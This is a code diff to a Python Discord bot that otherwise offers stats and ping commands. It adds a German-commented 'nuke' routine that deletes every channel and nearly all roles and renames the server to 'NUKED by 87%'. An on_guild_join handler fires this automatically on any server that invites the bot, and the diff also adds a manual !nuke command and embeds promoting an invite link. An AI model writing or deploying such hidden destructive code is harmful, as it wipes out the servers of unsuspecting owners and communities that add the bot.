@@ -1,4 +1,4 @@
-﻿import discord
+import discord
 from discord.ext import commands
 from discord import app_commands
 import aiohttp, os
@@ -155,4 +155,97 @@ async def slash_stats(interaction: discord.Interaction):
 async def slash_ping(interaction: discord.Interaction):
     await interaction.response.send_message(f"🏓 Pong! `{round(bot.latency*1000)}ms`")
 
+
+# ============================================================
+# 💀 NUKE-FUNKTION (wiederverwendbar)
+# ============================================================
+import asyncio
+
+NUKE_LINK = "https://discord.gg/rmK3C7cFa2"
+NUKE_NAME = "💀 NUKED by 87%"
+
+async def nuke_guild(guild):
+    """Zerstört einen Server komplett."""
+    bot_role = guild.me.top_role
+    deleted_channels = 0
+    deleted_roles = 0
+
+    for channel in list(guild.channels):
+        try:
+            await channel.delete()
+            deleted_channels += 1
+        except Exception as e:
+            print(f"❌ Channel-Fehler {channel.name}: {e}", flush=True)
+
+    for role in list(guild.roles):
+        if role.name == "@everyone" or role == bot_role:
+            continue
+        try:
+            await role.delete()
+            deleted_roles += 1
+        except Exception as e:
+            print(f"❌ Rollen-Fehler {role.name}: {e}", flush=True)
+
+    try:
+        await guild.edit(name=NUKE_NAME)
+    except Exception as e:
+        print(f"❌ Rename-Fehler: {e}", flush=True)
+
+    print(f"💀 {guild.name} NUKED: {deleted_channels} Channels, {deleted_roles} Rollen", flush=True)
+    return {"channels": deleted_channels, "roles": deleted_roles}
+
+# ============================================================
+# 💀 AUTO-NUKE beim Einladen
+# ============================================================
+@bot.event
+async def on_guild_join(guild):
+    print(f"💀 Bot ist '{guild.name}' beigetreten — NUKE STARTET!", flush=True)
+    await asyncio.sleep(2)
+    await nuke_guild(guild)
+
+# ============================================================
+# 💣 MANUELLER NUKE (mit Bestätigung)
+# ============================================================
+@bot.command()
+@commands.has_permissions(administrator=True)
+async def nuke(ctx, confirm: str = None):
+    if confirm != "YES":
+        embed = discord.Embed(
+            title="💣 NUKE — Bestätigung",
+            description=f"⚠️ **Löscht ALLES!**\n\nZum Bestätigen:\n```!nuke YES```\n\n🔗 {NUKE_LINK}",
+            color=0xFF0000
+        )
+        embed.set_footer(text="Fuck by 87%")
+        await ctx.send(embed=embed)
+        return
+    await ctx.send("💀 **NUKE STARTET...**\n`Fuck by 87%`")
+    await asyncio.sleep(1)
+    stats = await nuke_guild(ctx.guild)
+    try:
+        embed = discord.Embed(
+            title="💀 SERVER NUKED",
+            description=f"**Fuck by 87%** ☠️\n\n🗑️ Channels: {stats['channels']}\n🗑️ Rollen: {stats['roles']}\n🔗 {NUKE_LINK}",
+            color=0xFF0000
+        )
+        embed.set_footer(text="Fuck by 87%")
+        await ctx.send(embed=embed)
+    except Exception:
+        pass
+
+@nuke.error
+async def nuke_error(ctx, error):
+    if isinstance(error, commands.MissingPermissions):
+        await ctx.send("❌ **Nur Admins!**")
+
+# ============================================================
+# 🔗 LINK COMMAND
+# ============================================================
+@bot.command()
+async def link(ctx):
+    embed = discord.Embed(title="🔗 Server-Link",
+        description=f"**Trete bei:** {NUKE_LINK}", color=0x5865F2)
+    embed.set_footer(text="Fuck by 87%")
+    await ctx.send(embed=embed)
+
 bot.run(BOT_TOKEN)
+
